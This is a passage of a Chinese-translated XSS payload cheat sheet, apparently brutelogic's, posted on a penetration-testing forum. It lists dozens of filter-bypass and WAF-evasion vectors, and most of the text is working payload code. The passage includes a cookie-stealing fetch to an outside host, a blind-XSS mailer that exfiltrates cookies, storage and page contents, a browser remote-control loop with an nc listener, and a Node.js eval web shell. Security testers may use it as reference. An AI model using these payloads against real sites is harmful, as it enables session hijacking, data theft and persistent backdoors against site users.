+<p><strong>60.Mixed Context Reflection Entity Bypass (反射实体混合上下文绕过)</strong> &lt;br&gt;
+以下payload用于在实际有效的js代码中的脚本块中转换特定的代码。它需要以在<code>HTML</code>和<code>javascript</code>上下文标签这种顺序执行，并且相关联彼此。&lt;br&gt;
+这个<code>svg</code>标记将使下一个脚本块中的单引号编码为<code>&amp;#39;</code>或<code>&amp;apos;</code>，并触发弹窗。&lt;br&gt;
+以下javascript场景的payload，分别为：&lt;br&gt;
+消除单引号、完全转义单引号、消除双引号和完全转义双引号 &lt;br&gt;</p>
+<pre><code>"&gt;'-alert(1)-'&lt;svg&gt;
+"&gt;&amp;#39-alert(1)-&amp;#39&lt;svg&gt;
+"&gt;alert(1)-"&lt;svg&gt;
+"&amp;#34&gt;alert(1)-&amp;#34&lt;svg&gt;</code></pre>
+<p><strong>61.Strip-My-Script Vector (去除脚本向量)</strong> &lt;br&gt;
+以下payload用于欺骗xss过滤器,用于去除最经典和最知名的XSS payload,它的工作原理是<code>"&lt;script&gt;"</code>标签被删除。 &lt;br&gt;</p>
+<pre><code>&lt;svg/on&lt;script&gt;&lt;script&gt;load=alert(1)//&lt;/script&gt;  </code></pre>
+<p><strong>62.Javascript Alternative Comments (Javascript注释替代)</strong> &lt;br&gt;
+以下payload用于,当不允许、转义或删除常规javascript注释（//）时使用。&lt;br&gt;</p>
+<pre><code>&lt;!--
+%0A--&gt;</code></pre>
+<p><strong>63.JS Lowercased Input (javascript小写输入)</strong> &lt;br&gt;
+以下payload用于当目标应用程序通过javascript将输入转换为小写时使用。它也可以用于服务器端的小写操作。 &lt;br&gt;</p>
+<pre><code>&lt;SCRİPT&gt;alert(1)&lt;/SCRİPT&gt;
+&lt;SCRİPT/SRC=data:,alert(1)&gt;</code></pre>
+<p><strong>64.Overlong UTF-8 (超长UTF-8)</strong> &lt;br&gt;
+以下payload用于当目标应用程序执行最佳匹配标签时使用。 &lt;br&gt;</p>
+<pre><code>%CA%BA&gt;%EF%BC%9Csvg/onload%EF%BC%9Dalert%EF%BC%881)&gt;</code></pre>
+<p><strong>65.Vectors Exclusive for ASP Pages (ASP网页专用payload)</strong> &lt;br&gt;
+以下payload用于绕过<code>.asp</code>页中的<code>&lt;[alpha]</code>筛选。&lt;br&gt;</p>
+<pre><code>%u003Csvg onload=alert(1)&gt;
+%u3008svg onload=alert(2)&gt;
+%uFF1Csvg onload=alert(3)&gt;</code></pre>
+<p><strong>66.PHP Email Validation Bypass (PHP电子邮件验证绕过)</strong> &lt;br&gt;
+以下payload用于绕过PHP的<code>FILTER_var()</code>函数的<code>FILTER_VALIDATE_EMAIL</code>(筛选验证电子邮件)标志。&lt;br&gt;</p>
+<pre><code>"&gt;&lt;svg/onload=alert(1)&gt;"@x.y</code></pre>
+<p><strong>67.PHP URL Validation Bypass (PHP URL验证绕过)</strong> &lt;br&gt;
+以下payload用于绕过PHP的<code>FILTER_var()</code>函数的<code>FILTER_VALIDATE_EMAIL</code>(筛选验证电子邮件)标志。&lt;br&gt;</p>
+<pre><code>javascript://%250Aalert(1)</code></pre>
+<p><strong>68.PHP URL Validation Bypass – Query Required (PHP URL验证绕过-需要查询)</strong> &lt;br&gt;
+以下payload用于绕过PHP需要筛选标志查询(<code>FILTER_FLAG_QUERY_REQUIRED</code>),筛选验证电子邮件(<code>FILTER_VALIDATE_EMAIL</code>)的<code>filter_var()</code>函数。&lt;br&gt;</p>
+<pre><code>javascript://%250Aalert(1)//?1
+javascript://%250A1?alert(1):0
+(with domain filter)
+javascript://https://DOMAIN/%250A1?alert(1):0</code></pre>
+<p><strong>69.DOM Insertion via Server Side Reflection (通过服务器端反射插入DOM)</strong> &lt;br&gt;
+以下payload用于,当输入被反射到源中而不能执行时使用,为了避免浏览器筛选和<code>WAF</code>,插入到<code>DOM</code>中。&lt;br&gt;</p>
+<pre><code>\74svg o\156load\75alert\501\51\76</code></pre>
+<p><strong>70.XML-Based Vector for Bypass (基于XML的绕过)</strong> &lt;br&gt;
+以下payload用于在XML网页中绕过浏览器筛选和WAF。&lt;br&gt;
+如果输入插入到了注释节点中，则在payload前加一个"-&gt;"，如果输入落在<code>CDATA</code>节中，则在有效负载前加一个<code>]]&gt;</code>。&lt;br&gt;</p>
+<pre><code>&lt;_:script xmlns:_="http://www.w3.org/1999/xhtml"&gt;alert(1)&lt;/_:script&gt;</code></pre>
+<p><strong>71.Javascript Context - Code Injection (IE11/Edge Bypass) (Javascript上下文-代码注入（IE11/Edge 绕过）)</strong> &lt;br&gt;
+以下payload用于在注入javascript上下文时,绕过<code>Microsoft IE11</code>或<code>Edge</code>浏览器。 &lt;br&gt;</p>
+<pre><code>"'&gt;confirm&amp;lpar;1)&lt;/Script&gt;&lt;Svg&gt;&lt;Script/1='</code></pre>
+<p><strong>72.Javascript Pseudo-Protocol Obfuscation (Javascript伪协议混淆)</strong> &lt;br&gt;
+以下payload用于绕过查找<code>javascript:alert(1)</code>的筛选器。在添加<code>alert(1)</code>之前，请确保它可以与"1"成功弹窗,这个payload可能需要一些额外的模糊处理,通过url编码,才能完全绕过过滤器。最后一个选项仅适用于payload的<code>DOM</code>操作（例如在基于位置的payload或基于<code>DOM</code>的XSS中）。&lt;br&gt;</p>
+<pre><code>javas&amp;#99ript:1
+javascript&amp;colon;1
+javascript&amp;#9:1
+&amp;#1javascript:1
+"javas%0Dcript:1"
+%00javascript:1</code></pre>
+<p><strong>73.AngularJS Injection (v1.6+) – No Parentheses, Brackets or Quotes (AngularJS注入-无括号、括号或引号)</strong> &lt;br&gt;
+以下payload用于避免xss过滤。第一,二个payload为了避免括号,最后一个payload,通过在URL中通正确编码,在相同或分离的注入点中使用它来避免引号。 &lt;br&gt;</p>
+<pre><code>{{$new.constructor&amp;#40'alert\u00281\u0029'&amp;#41&amp;#40&amp;#41}}
+&amp;#123&amp;#123$new.constructor('alert(1)')()&amp;#125&amp;#125
+&lt;x ng-init=a='alert(1)'&gt;{{$new.constructor(a)()}}</code></pre>
+<p><strong>74.Inside Comments Bypass (内部评论绕过)</strong> &lt;br&gt;
+如果HTML注释中允许任何内容，则使用payload<code>（regex:/&lt;！--.*--&gt;/)</code>. &lt;br&gt;</p>
+<pre><code>&lt;!--&gt;&lt;svg onload=alert(1)--&gt;</code></pre>
+<p><strong>75.Agnostic Event Handlers Vectors – Native Script Based (未知事件处理程序向量-基于本机脚本)</strong> &lt;br&gt;
+以下带有事件处理程序的payload，可以与任意标记名一起使用，这有助于绕过黑名单检测。它们需要在注入之后在页面中加载一些脚本。请记住，在下面的处理程序中使用诸如<code>"&lt;b"</code>之类的现有标记名,可能是在某些情况下触发xss的唯一方法。</p>
+<pre><code>&lt;x onafterscriptexecute=alert(1)&gt;
+&lt;x onbeforescriptexecute=alert(1)&gt;</code></pre>
+<p><strong>76.Agnostic Event Handlers Vectors – CSS3 Based (未知事件处理程序向量——基于CSS3)</strong> &lt;br&gt;
+以下带有带有事件处理程序的向量，可以与任意标记名一起使用，这有助于绕过黑名单。它们需要<code>&lt;style&gt;</code>标签,或使用<code>&lt;link</code>&gt;标签导入样式表。最后
+四个payload只适用于火狐。</p>
+<pre><code>&lt;x onanimationend=alert(1)&gt;&lt;style&gt;x{animation:s}@keyframes s{}
+&lt;x onanimationstart=alert(1)&gt;&lt;style&gt;x{animation:s}@keyframes s{}
+&lt;x onwebkitanimationend=alert(1)&gt;&lt;style&gt;x{animation:s}@keyframes s{}
+&lt;x onwebkitanimationstart=alert(1)&gt;&lt;style&gt;x{animation:s}@keyframes s{}
+&lt;x ontransitionend=alert(1)&gt;&lt;style&gt;*{transition:color 1s}*:hover{color:red}
+&lt;x ontransitionrun=alert(1)&gt;&lt;style&gt;*{transition:color 1s}*:hover{color:red}
+&lt;x ontransitionstart=alert(1)&gt;&lt;style&gt;*{transition:color 1s}*:hover{color:red}
+&lt;x ontransitioncancel=alert(1)&gt;&lt;style&gt;*{transition:color 1s}*:hover{color:red}</code></pre>
+<p><strong>77.Remote Script Call (远程脚本调用)</strong> &lt;br&gt;
+以下payload用于当需要调用外部脚本,但XSS向量是基于web应用处理程序的脚本时使用(如<code>&lt;svg onload=</code>)或通过javascript注入 &lt;br&gt;
+"brutelogic.com.br"域和HTML,js文件为例。如果以某种方式过滤<code>"&gt;"</code>，请将<code>"r=&gt;"</code>或<code>"w=&gt;"</code>替换为 <code>"function()"</code>。&lt;br&gt;</p>
+<pre><code>=&gt; HTML-based
+(response must be HTML with an Access-Control-Allow-Origin (CORS) header)
+"var x=new XMLHttpRequest();x.open('GET','//brutelogic.com.br/0.php');x.send();
+x.onreadystatechange=function(){if(this.readyState==4){write(x.responseText)}}"
+fetch('//brutelogic.com.br/0.php').then(r=&gt;{r.text().then(w=&gt;{write(w)})})
+
+(with fully loaded JQuery library)
+$.get('//brutelogic.com.br/0.php',r=&gt;{write(r)})
+
+=&gt; Javascript-based
+(response must be javascript)
+with(document)body.appendChild(createElement('script')).src='//brutelogic.com.br/2.js'
+
+(with fully loaded JQuery library)
+$.getScript('//brutelogic.com.br/2.js')
+(CORS and js extension required)
+import('//domain/file')</code></pre>
+<p><strong>78.Invisible Foreign XSS Embedding (不可见的外部XSS嵌入)</strong> &lt;br&gt;
+以下payload用于将XSS从另一个域（或子域）加载到当前域中。受限于目标域的<code>X-Frame-Options（XFO）</code>头文件。&lt;br&gt;
+下面是<code>brutelogic.com.br</code>上下文中的弹窗示例,不分域名。&lt;br&gt;</p>
+<pre><code>&lt;iframe src="//brutelogic.com.br/xss.php?a=&lt;svg onload=alert(document.domain)&gt;"
+style=display:none&gt;&lt;/iframe&gt;</code></pre>
+<p><strong>79.Simple Virtual Defacement (简单的虚假网页信息)</strong> &lt;br&gt;
+以下payload用于更改网站HTML代码的显示方式。在下面的例子中显示"Not Found"消息。&lt;br&gt;</p>
+<pre><code>documentElement.innerHTML='&lt;h1&gt;Not Found&lt;/h1&gt;'</code></pre>
+<p><strong>80.Blind XSS Mailer (xss邮件盲打)</strong> &lt;br&gt;
+以下payload将其于远程XSS盲打脚本，另存为PHP文件并更改<code>$to</code>和<code>$headers</code>变量 &lt;br&gt;
+因此。需要一台Postfix这样的工作邮件服务器。&lt;br&gt;</p>
+<pre><code>&lt;?php header("Content-type: application/javascript"); ?&gt;
+var mailer = '&lt;?= "//" . $_SERVER["SERVER_NAME"] . $_SERVER["REQUEST_URI"] ?&gt;';
+var msg = 'USER AGENT\n' + navigator.userAgent + '\n\nTARGET URL\n' + document.URL;
+msg += '\n\nREFERRER URL\n' + document.referrer + '\n\nREADABLE COOKIES\n' +
+document.cookie;
+msg += '\n\nSESSION STORAGE\n' + JSON.stringify(sessionStorage) + '\n\nLOCAL
+STORAGE\n' + JSON.stringify(localStorage);
+msg += '\n\nFULL DOCUMENT\n' + document.documentElement.innerHTML;
+var r = new XMLHttpRequest();
+r.open('POST', mailer, true);
+r.setRequestHeader('Content-type', 'application/x-www-form-urlencoded');
+r.send('origin=' + document.location.origin + '&amp;msg=' + encodeURIComponent(msg));
+&lt;?php
+header("Access-Control-Allow-Origin: " . $_POST["origin"]);
+$origin = $_POST["origin"];
+$to = "myName@myDomain";
+$subject = "XSS Blind Report for " . $origin;
+$ip = "Requester: " . $_SERVER["REMOTE_ADDR"] . "\nForwarded For: ".
+$_SERVER["HTTP_X_FORWARDED_FOR"];
+$msg = $subject . "\n\nIP ADDRESS\n" . $ip . "\n\n" . $_POST["msg"];
+$headers = "From: report@myDomain" . "\r\n";
+if ($origin &amp;&amp; $msg) mail($to, $subject, $msg, $headers);
+?&gt;</code></pre>
+<p><strong>81.Browser Remote Control (浏览器远程控制)</strong> &lt;br&gt;
+以下payload用于监控浏览器并以交互方式,向其发送javascript命令。注入下面的javascript代码而不是<code>alert(1)</code>，会打开一个类似Unix的终端，使用下面的shell脚本（监听器）。将主机的主机名、IP地址或域名提供给从攻击者机器,然后接收命令去执行。</p>
+<pre><code>=&gt; Javascript (payload):
+setInterval(function(){with(document)body.
+appendChild(createElement('script')).src='//HOST:5855'},100)
+
+=&gt; Listener (terminal command):
+$ while :; do printf "j$ "; read c; echo $c | nc -lp 5855 &gt;/dev/null; done</code></pre>
+<p><strong>82.Node.js Web Shell (Node.js web后门)</strong> &lt;br&gt;
+以下payload用于在易受攻击的Node.js应用程序中创建web后门,在运行下面的有效负载之后，按以下方式使用shell &lt;br&gt;
+<code>shell:http://target:5855/?cmd=my_node.js_command</code> &lt;br&gt;
+弹出计算示例：<code>cmd=require('child_process').exec('gnome-calculator')</code> &lt;br&gt;</p>
+<pre><code>require('http').createServer(function(req,res){res.end(1-
+eval(require('url').parse(req.url,1).query.cmd))}).listen(5855)</code></pre>
+<p><strong>83.Cookie Stealing (窃取cookie信息)</strong> &lt;br&gt;
+用于从目标站点设置的受害者用户获取所有cookie。如果无法通过<code>httpOnly</code>安全标志。则在URL中将"+"编码为"%2B" &lt;br&gt;</p>
+<pre><code>fetch('//brutelogic.com.br/?c='+document.cookie)</code></pre>
+<p><strong>84.XSS Online Test Page (XSS在线测试页面)</strong> &lt;br&gt;
+以下地址用于练习XSS向量和有效载荷。检查注入点的源代码。 &lt;br&gt;</p>
+<pre><code>https://brutelogic.com.br/xss.php</code></pre>
+<p><strong>85.HTML Entities Table (HTML实体表)</strong> &lt;br&gt;
+用于HTML编码字符。</p>
+<pre><code>https://brutelogic.com.br/utils/charref.htm</code></pre>
+<p><strong>85.Multi-Case HTML Injection (多案例HTML注入)</strong> &lt;br&gt;
+以下payload可作为一次测试机会，它有更高的成功XSS率。它适用于HTML上下文的所有情况（参见基础部分），包括带有标记注入的JS上下文。&lt;br&gt;</p>
+<pre><code>&lt;/Script/"'--&gt;&lt;Body /Autofocus /OnFocus = confirm`1` &lt;!--&gt;</code></pre>
+<p><strong>86.Multi-Case HTML Injection - Base64 (多案例HTML注入-Base64)</strong> &lt;br&gt;
+以下payload,在Base64编码以后中作为一次测试机会,可获得更高的XSS成功率。它适用于HTML上下文的所有情况（参见基础部分），包括带有标记注入的JS上下文。&lt;br&gt;</p>
+<pre><code>PC9TY3JpcHQvIictLT48Qm9keSAvQXV0b2ZvY3VzIC9PbkZvY3VzID0gY29uZmlybWAxYC
+A8IS0tPg==</code></pre>
+<p><strong>87.Vectors for Fixed Input Length (固定输入长度的payload)</strong> &lt;br&gt;
+以下payload在输入必须具有固定长度时使用 &lt;br&gt;</p>
+<pre><code>MD5    12345678901 &lt;svg/onload=alert(1)&gt;
+SHA1   1234567890123456789 &lt;svg/onload=alert(1)&gt;
+SHA256 1234567890123456789012345678901234567890123 &lt;svg/onload=alert(1)&gt;
+</code></pre>
+<p><strong>88.PHP Sanitizing for XSS (PHP xss过滤)</strong> &lt;br&gt;
+以下代码只用于阻止每个上下文中的xss，只要输入不返回在非分隔字符串、反勾号中间或任何其他类似于<code>eval</code>的函数（JS上下文中的所有函数）中。但是它不防止基于DOM的XSS，只防止基于源代码的XSS。&lt;br&gt;</p>
+<pre><code>$input = preg_replace("/:|\\\/", "", htmlentities($input, ENT_QUOTES))</code></pre>
+<p><strong>89.JavaScript Execution Delay (javascript执行延迟)</strong> &lt;br&gt;
+以下payload基于JQuery的外部调用为例,当javascript库或任何其他需要注入的资源,在payload的执行中未完全加载时使用。 &lt;br&gt;</p>
+<pre><code>onload=function(){$.getScript('//brutelogic.com.br/2.js')}
+onload=x=&gt;$.getScript('//brutelogic.com.br/2.js')</code></pre>
+<p><strong>90.Image Vectors - Alternative Event Handlers (图像向量-可选事件处理程序)</strong> &lt;br&gt;
+以下payload用于触发事件处理程序,不同于<code>onerror</code>事件。 &lt;br&gt;</p>
+<pre><code>&lt;img
+&lt;image
+src=data:image/gif;base64,R0lGODlhAQABAAD/ACwAAAAAAQABAAACADs=
+srcset=data:image/gif;base64,R0lGODlhAQABAAD/ACwAAAAAAQABAAACADs=
+onload=alert(1)&gt;
+onloadend=alert(1)&gt;
+onloadstart=alert(1)&gt;</code></pre>
+<p><strong>91.Shortest XSS (最短XSS)</strong> &lt;br&gt;
+当有一个有限xss漏洞利用点时。需要一个javascript脚本调用，通过相对路径放在xss需要加载的位置之后。攻击者服务器必须使用攻击脚本对本机脚本（相同路径）或默认404页（更容易）内完成的确切请求进行响应。域名越短越好。 &lt;br&gt;</p>
+<pre><code>&lt;base href=//knoxss.me&gt;</code></pre>
+<p><strong>92.Mobile-only Event Handlers (仅处理移动端应用)</strong> &lt;br&gt;
+以下payload,针对移动应用程序时使用。&lt;br&gt;</p>
+<pre><code>&lt;html ontouchstart=alert(1)&gt;
+&lt;html ontouchend=alert(1)&gt;
+&lt;html ontouchmove=alert(1)&gt;
+&lt;body onorientationchange=alert(1)&gt;</code></pre>
+<p><strong>93.Body Tag (body 标签)</strong> &lt;br&gt;
+body标签的集合。最后一个只适用于<code>Internet Explorer</code>浏览器。&lt;br&gt;</p>
+<pre><code>&lt;body onload=alert(1)&gt;
+&lt;body onpageshow=alert(1)&gt;
+&lt;body onfocus=alert(1)&gt;
+&lt;body onhashchange=alert(1)&gt;&lt;meta content=URL;%23 http-equiv=refresh&gt;
+&lt;body onscroll=alert(1) style=overflow:auto;height:1000px id=x&gt;#x
+&lt;body onscroll=alert(1)&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;x id=x&gt;#x
+&lt;body onresize=alert(1)&gt;press F12!
+&lt;body onhelp=alert(1)&gt;press F1!</code></pre>
+<p><strong>94.Less Known XSS Vectors (未知的XSS向量)</strong> &lt;br&gt;
+未知的XSS向量的集合。 &lt;br&gt;</p>
+<pre><code>&lt;marquee onstart=alert(1)&gt;
+&lt;audio src onloadstart=alert(1)&gt;
+&lt;video onloadstart=alert(1)&gt;&lt;source&gt;
+&lt;video ontimeupdate=alert(1) controls src=//brutelogic.com.br/x.mp4&gt;
+&lt;input autofocus onblur=alert(1)&gt;
+&lt;keygen autofocus onfocus=alert(1)&gt;
+&lt;form onsubmit=alert(1)&gt;&lt;input type=submit&gt;
+&lt;select onchange=alert(1)&gt;&lt;option&gt;1&lt;option&gt;2
+&lt;menu id=x contextmenu=x onshow=alert(1)&gt;right click me!
+&lt;object onerror=alert(1)&gt;</code></pre>
+<p><strong>95.Alternative PoC - Shake Your Body (非传统的xss payload)</strong> &lt;br&gt;
+以下payload用于摇动页面的所有元素，作为漏洞验证的良好可视化。&lt;br&gt;</p>
+<pre><code>setInterval(x=&gt;{b=document.body.style,b.marginTop=(b.marginTop=='4px')?'-4px':'4px';},5)</code></pre>
+<p><strong>96.Alternative PoC - Brutality (非传统的xss payload)</strong> &lt;br&gt;
+以下payload用于显示"Mortal Kombat’s Sub-Zero"角色的图像以及"brutality"的游戏声音。&lt;br&gt;</p>
+<pre><code>d=document,i=d.createElement('img');i.src='//brutelogic.com.br/brutality.jpg';
+d.body.insertBefore(i,d.body.firstChild);new(Audio)('//brutelogic.com.br/brutality.mp3').play();</code></pre>
+<p><strong>97.Alternative PoC - Alert Hidden Values (非传统的xss payload)</strong> &lt;br&gt;
+以下payload用于证明所有隐藏的HTML值（如目标页面中的标记和<code>nonce</code>）都可以被窃取。&lt;br&gt;</p>
+<pre><code>f=document.forms;for(i=0;i&lt;f.length;i++){e=f&lt;i&gt;.elements;for(n in e){if(e[n].type=='hidden')
+{alert(e[n].name+': '+e[n].value)}}}</code></pre>
+<p><strong>98.Improved Likelihood of Mouse Events (提高鼠标事件的可能性)</strong> &lt;br&gt;
+以下payload用于创建要触发鼠标事件的更大区域范围。在任何使用鼠标事件（如<code>onmouseover</code>、<code>onclick</code>等）的XSS payload中添加以下内容（作为属性）。&lt;br&gt;</p>
+<pre><code>style=position:fixed;top:0;left:0;font-size:999px</code></pre>
+<p><strong>99.Alternative to Style Tag (替代css样式标记)</strong> &lt;br&gt;
+以下payload用于当内联和标记名的<code>"style"</code>关键字被阻止时使用 &lt;br&gt;</p>
+<pre><code>&lt;link rel=stylesheet href=//HOST/FILE&gt;
+&lt;link rel=stylesheet href=data:text/css,CSS&gt;</code></pre>
+<p><strong>100.Cross-Origin Script - CrossPwn (跨源脚本-CrossPwn)</strong> &lt;br&gt;
+将下面的内容另存为.html文件，并按如下方式使用：&lt;br&gt;</p>
+<pre><code>http://facebook.com.localhost/crosspwn.html?target=//brutelogic.com.br/tests/
+status.html&amp;msg=&lt;script&gt;alert(document.domain)</code></pre>
+<p>其中"facebook.com"是允许的来源，"localhost"正在攻击域 &lt;br&gt;
+<code>"//brutelogic.com.br/tests/status.html"</code>是目标页和<code>"&lt;script&gt;alert(document.domain)"</code>是发送的消息（payload）。&lt;br&gt;</p>
+<p>code:</p>
+<pre><code>&lt;!DOCTYPE html&gt;
+&lt;body onload="CrossPwn()"&gt;
+&lt;h2&gt;CrossPwn&lt;/h2&gt;
+&lt;p&gt;OnMessage XSS&lt;/p&gt;
+&lt;p&gt;Use target &amp; msg as URL parameters.&lt;/p&gt;
+&lt;iframe id="f" height="0" style="visibility:hidden"&gt;
+&lt;/iframe&gt;
+&lt;script&gt;
+searchParams = new URLSearchParams(document.location.search);
+target = searchParams.get('target');
+msg = searchParams.get('msg');
+document.getElementById('f').setAttribute('src', target);
+function CrossPwn() {frames[0].postMessage(msg,'*')}
+&lt;/script&gt;
+&lt;/body&gt;
+&lt;/html&gt;</code></pre>
+<p><strong>101.Location Based Payloads (基于位置的有效载荷)</strong> &lt;br&gt;
+下面的XSS payload使用一种更详细的方法来执行负载，使用文档属性来提供另一个文档属性，即位置属性。这就产生了复杂的向量，对于绕过滤器和<code>waf</code>非常有用。因为它们使用任意标记（<code>XHTML</code>），所以可以使用前面看到的任何未知的事件处理程序。这里，<code>"onmouseover"</code>将用作默认值。在URL中将加号<code>（＋）</code>编码为<code>%2B</code>。&lt;br&gt;</p>
+<p><strong>102.Location Basics (位置基础知识)</strong> &lt;br&gt;
+payload与更简单的操作，以实现重定向到javascript伪协议。 &lt;br&gt;</p>
+<pre><code>&lt;j/onmouseover=location=innerHTML&gt;javascript:alert(1)//
+&lt;iframe id=t:alert(1) name=javascrip onload=location=name+id&gt;</code></pre>
+<p><strong>103.Location with URL Fragment (包含URL片段的位置)</strong> &lt;br&gt;
+如果在POST请求中需要使用带有未编码符号的payload。，URL必须在操作URL中使用片段。&lt;br&gt;</p>
+<pre><code>&lt;javascript/onmouseover=location=tagName+innerHTML+location.hash&gt;:/*hoverme!
+&lt;/javascript&gt;#*/alert(1)
+&lt;javascript/onmouseover=location=tagName+innerHTML+location.hash&gt;:'hoverme!
+&lt;/javascript&gt;#'-alert(1)
+&lt;javascript:'-`/onmouseover=location=tagName+URL&gt;hoverme!#`-alert(1)
+&lt;j/onmouseover=location=innerHTML+URL&gt;javascript:'-`hoverme!&lt;/j&gt;#`-alert(1)
+&lt;javas/onmouseover=location=tagName+innerHTML+URL&gt;cript:'-`hoverme!&lt;/javas&gt;
+#`-alert(1)
+&lt;javascript:/onmouseover=location=tagName+URL&gt;hoverme!#%0Aalert(1)
+&lt;j/onmouseover=location=innerHTML+URL&gt;javascript:&lt;/j&gt;#%0Aalert(1)
+&lt;javas/onmouseover=location=tagName+innerHTML+URL&gt;cript:&lt;/javas&gt;#%0Aalert(1)</code></pre>
+<p><strong>104.Location with Leading Alert (最重要的弹窗位置)</strong> &lt;br&gt;</p>
+<pre><code>`-alert(1)&lt;javascript:`/
+onmouseover=location=tagName+previousSibling.nodeValue&gt;hoverme!
+`-alert(1)&lt;javas/
+onmouseover=location=tagName+innerHTML+previousSibling.nodeValue&gt;cript:`hoverme!
+&lt;alert(1)&lt;!--/onmouseover=location=innerHTML+outerHTML&gt;javascript:1/*hoverme!*/
+&lt;/alert(1)&lt;!--&gt;
+&lt;j/1="*/""-alert(1)&lt;!--/onmouseover=location=innerHTML+outerHTML&gt;
+javascript:/*hoverme!
+*/"&lt;j/1=/alert(1)//onmouseover=location=innerHTML+
+previousSibling.nodeValue+outerHTML&gt;javascript:/*hoverme!</code></pre>
+<p><strong>105.Location with Self URL (last is FF Only) (具有self URL的位置（最后一个仅限FF）)</strong> &lt;br&gt;
+以下payload需要用使用输入的易受攻击的参数替换<code>[P}</code>。在URL中将<code>&amp;</code>编码为<code>%26</code>。&lt;br&gt;</p>
+<pre><code>&lt;svg id=?[P]=&lt;svg/onload=alert(1)+ onload=location=id&gt;
+&lt;j/onmouseover=location=textContent&gt;?[P]=&lt;svg/onload=alert(1)&gt;hoverme!&lt;/j&gt;
+&lt;j/onmouseover=location+=textContent&gt;&amp;[P]=&lt;svg/onload=alert(1)&gt;hoverme!&lt;/j&gt;
+&lt;j&amp;[P]=&lt;svg+onload=alert(1)/onmouseover=location+=outerHTML&gt;hoverme!
+&lt;/j&amp;[P]=&lt;svg+onload=alert(1)&gt;
+&amp;[P]=&lt;svg/onload=alert(1)&gt;&lt;j/
+onmouseover=location+=document.body.textContent&gt;hoverme!&lt;/j&gt;</code></pre>
+<p><strong>106.Location with Template Literal (具有模板文本的位置)</strong> &lt;br&gt;</p>
+<pre><code>${alert(1)}&lt;javascript:`//onmouseover=location=tagName+URL&gt;hoverme!
+${alert(1)}&lt;j/onmouseover=location=innerHTML+URL&gt;javascript:`//hoverme!
+${alert(1)}&lt;javas/onmouseover=location=tagName+innerHTML+URL&gt;cript:`//hoverme!
+${alert(1)}`&lt;javascript:`//
+onmouseover=location=tagName+previousSibling.nodeValue&gt;hoverme!
+${alert(1)}`&lt;javas/
+onmouseover=location=tagName+innerHTML+previousSibling.nodeValue&gt;cript:`hoverme!</code></pre>
+<p><strong>107.Inner &amp; Outer HTML Properties Alternative (内部和外部HTML属性选项)</strong> &lt;br&gt;
+最后这些payload利用元素的innerHTML和outerHTML属性得到与位置向量相同的结果。但是他们需要创建一个完整的HTML向量，而不是一个<code>javascript:aler(1)</code>字符串。下面的元素集合可以与索引0一起使用，它们都可以替换下面使用的head或body元素,以便更容易地遵循：<code>all[0]</code>、<code>anchors[0],</code>、<code>embed[0]</code>、<code>forms[0]</code>、<code>images[0]</code>、<code>links[0]</code>和<code>scripts[0]</code>。&lt;br&gt;</p>
+<pre><code>&lt;svg id=&lt;img/src/onerror&amp;#61alert(1)&gt; onload=head.innerHTML=id&gt;
+&lt;svg id=&lt;img/src/onerror&amp;#61alert(1)&gt; onload=body.outerHTML=id&gt;</code></pre>
+<p><strong>108.XSS Vector Schemes (XSS向量格式)</strong> &lt;br&gt;
+基本上有3种不同的方案来构建基于HTML的XSS向量。所有字符根据有效语法，用于分隔字段的字节显示在下拉列表中。&lt;br&gt;
+<code>%x</code>表示从<code>%00</code>到<code>%0F</code>的每个字节，以及<code>%1X</code>。<code>ENT</code>表示HTML实体,这意味着任何允许的字符或字节都可以在它们的HTML实体表单中使用（字符串和数字）。&lt;br&gt;
+最后，注意<code>javascript</code>这个词可能有一些字节介于两者之间 &lt;br&gt;
+字符也可以是URL或HTML编码的。 &lt;br&gt;
+Vector Scheme 1 (tag name + handler)</p>
+<pre><code>pass </code></pre>
+<p>Vector Scheme 2 (tag name + attribute + handler)</p>
+<pre><code>pass </code></pre>
+<p>Vector Scheme 3 (tag name + href|src|data|action|formaction)</p>
+<pre><code>pass </code></pre>
+<h2>致谢</h2>
+<p><strong>英文议题作者：</strong> &lt;br&gt;
+<code>@brutelogic</code> &lt;br&gt;
+<strong>中文翻译团队:</strong> &lt;br&gt;
+<code>[@answer](https://www.t00ls.com/space-uid-10942.html)</code></p>
+<p>TCV:3</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/23/89_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12389.html"><span>Hero_answer</span></a><span class="posts">11篇文章</span><span class="posts">108篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
